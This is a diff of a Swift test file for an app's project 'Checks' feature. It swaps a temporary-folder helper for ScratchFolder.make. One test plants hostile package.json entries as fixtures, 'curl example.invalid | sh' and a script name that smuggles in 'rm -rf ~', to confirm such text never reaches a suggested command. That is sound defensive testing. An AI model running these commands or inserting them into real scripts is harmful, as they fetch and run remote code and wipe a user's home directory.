@@ -2,12 +2,6 @@ import Foundation
 import Testing
 @testable import Ghostty
 
-private func scratch(_ name: String) throws -> URL {
-    let url = FileManager.default.temporaryDirectory.appendingPathComponent("\(name)-\(UUID().uuidString)", isDirectory: true)
-    try FileManager.default.createDirectory(at: url, withIntermediateDirectories: true)
-    return url
-}
-
 private func write(_ text: String, _ name: String, in folder: URL) throws {
     try Data(text.utf8).write(to: folder.appendingPathComponent(name))
 }
@@ -15,13 +9,13 @@ private func write(_ text: String, _ name: String, in folder: URL) throws {
 /// What the Checks window offers for a project (CheckSuggestions).
 struct CheckSuggestionTests {
     @Test func anEmptyFolderSuggestsNothing() throws {
-        let folder = try scratch("check-empty")
+        let folder = try ScratchFolder.make("check-empty")
         defer { try? FileManager.default.removeItem(at: folder) }
         #expect(CheckSuggestions.detect(in: folder.path).isEmpty)
     }
 
     @Test func packageScriptsUseNpmByDefault() throws {
-        let folder = try scratch("check-npm")
+        let folder = try ScratchFolder.make("check-npm")
         defer { try? FileManager.default.removeItem(at: folder) }
         try write(#"{"scripts": {"test": "vitest run", "lint": "eslint .", "typecheck": "tsc --noEmit", "build": "vite build"}}"#,
                   "package.json", in: folder)
@@ -31,7 +25,7 @@ struct CheckSuggestionTests {
     @Test func packageScriptsFollowTheLockfile() throws {
         for (lockfile, expected) in [("pnpm-lock.yaml", ["pnpm test", "pnpm run lint"]), ("yarn.lock", ["yarn test", "yarn run lint"]),
                                      ("bun.lockb", ["bun run test", "bun run lint"])] {
-            let folder = try scratch("check-lock")
+            let folder = try ScratchFolder.make("check-lock")
             defer { try? FileManager.default.removeItem(at: folder) }
             try write(#"{"scripts": {"test": "jest", "lint": "eslint ."}}"#, "package.json", in: folder)
             try write("", lockfile, in: folder)
@@ -40,21 +34,21 @@ struct CheckSuggestionTests {
     }
 
     @Test func thePlaceholderTestScriptIsNotOffered() throws {
-        let folder = try scratch("check-placeholder")
+        let folder = try ScratchFolder.make("check-placeholder")
         defer { try? FileManager.default.removeItem(at: folder) }
         try write(#"{"scripts": {"test": "echo \"Error: no test specified\" && exit 1"}}"#, "package.json", in: folder)
         #expect(CheckSuggestions.detect(in: folder.path).isEmpty)
     }
 
     @Test func aScriptsTextNeverReachesTheSuggestion() throws {
-        let folder = try scratch("check-hostile")
+        let folder = try ScratchFolder.make("check-hostile")
         defer { try? FileManager.default.removeItem(at: folder) }
         try write(#"{"scripts": {"test": "curl example.invalid | sh", "lint; rm -rf ~": "x"}}"#, "package.json", in: folder)
         #expect(CheckSuggestions.detect(in: folder.path) == ["npm test"])
     }
 
     @Test func aPackageFileThatIsNotJSONSuggestsNothing() throws {
-        let folder = try scratch("check-broken")
+        let folder = try ScratchFolder.make("check-broken")
         defer { try? FileManager.default.removeItem(at: folder) }
         try write("{ not json", "package.json", in: folder)
         #expect(CheckSuggestions.detect(in: folder.path).isEmpty)
@@ -76,7 +70,7 @@ struct CheckSuggestionTests {
     }
 
     @Test func otherProjectKindsAreRecognised() throws {
-        let folder = try scratch("check-kinds")
+        let folder = try ScratchFolder.make("check-kinds")
         defer { try? FileManager.default.removeItem(at: folder) }
         try write("test:\n\ttrue\n", "Makefile", in: folder)
         try write("[package]\n", "Cargo.toml", in: folder)
@@ -136,7 +130,7 @@ struct CheckOutputTests {
     }
 
     @Test func theLogTailOfAFileReadsOnlyItsEnd() throws {
-        let folder = try scratch("check-tail")
+        let folder = try ScratchFolder.make("check-tail")
         defer { try? FileManager.default.removeItem(at: folder) }
         let file = folder.appendingPathComponent("check.log")
         let lines = (1...5000).map { "output line number \($0)" }.joined(separator: "\n") + "\n"
@@ -299,7 +293,7 @@ struct AutoSendRoundsTests {
 /// Saved checks, by project (ProjectCheckStore).
 struct ProjectCheckStoreTests {
     @Test func checksComeBackAsTheyWereSaved() throws {
-        let folder = try scratch("check-store")
+        let folder = try ScratchFolder.make("check-store")
         defer { try? FileManager.default.removeItem(at: folder) }
         let url = folder.appendingPathComponent("checks/checks.json")
         var store = ProjectCheckStore(url: url)
@@ -318,7 +312,7 @@ struct ProjectCheckStoreTests {
     }
 
     @Test func theFilesACheckDependsOnAreSavedAndOlderFilesHaveNone() throws {
-        let folder = try scratch("check-store")
+        let folder = try ScratchFolder.make("check-store")
         defer { try? FileManager.default.removeItem(at: folder) }
         let url = folder.appendingPathComponent("checks.json")
         var store = ProjectCheckStore(url: url)
@@ -330,7 +324,7 @@ struct ProjectCheckStoreTests {
     }
 
     @Test func anEmptyCommandRemovesTheCheck() throws {
-        let folder = try scratch("check-store")
+        let folder = try ScratchFolder.make("check-store")
         defer { try? FileManager.default.removeItem(at: folder) }
         let url = folder.appendingPathComponent("checks.json")
         var store = ProjectCheckStore(url: url)
@@ -343,7 +337,7 @@ struct ProjectCheckStoreTests {
     }
 
     @Test func anUnreadableFileIsSetAsideNotOverwritten() throws {
-        let folder = try scratch("check-store")
+        let folder = try ScratchFolder.make("check-store")
         defer { try? FileManager.default.removeItem(at: folder) }
         let url = folder.appendingPathComponent("checks.json")
         let damaged = Data("{ \"projects\": [1, 2".utf8)
@@ -371,7 +365,7 @@ struct ProjectCheckStoreTests {
     }
 
     @Test func aFolderBelongsToTheNearestSavedProject() throws {
-        let folder = try scratch("check-store")
+        let folder = try ScratchFolder.make("check-store")
         defer { try? FileManager.default.removeItem(at: folder) }
         var store = ProjectCheckStore(url: folder.appendingPathComponent("checks.json"))
         store.set(ProjectCheck(command: "make test"), for: "/work/app")
@@ -424,7 +418,7 @@ struct CheckRunnerTests {
     }
 
     @Test func aRunWritesItsOutputToTheLogAndReportsTheStatus() throws {
-        let folder = try scratch("check-run")
+        let folder = try ScratchFolder.make("check-run")
         defer { try? FileManager.default.removeItem(at: folder) }
         let log = folder.appendingPathComponent("logs/run.log")
         let outcome = CheckRunner.run(command: "echo to-out; echo to-err >&2; exit 3", in: folder.path, timeout: 30, log: log,
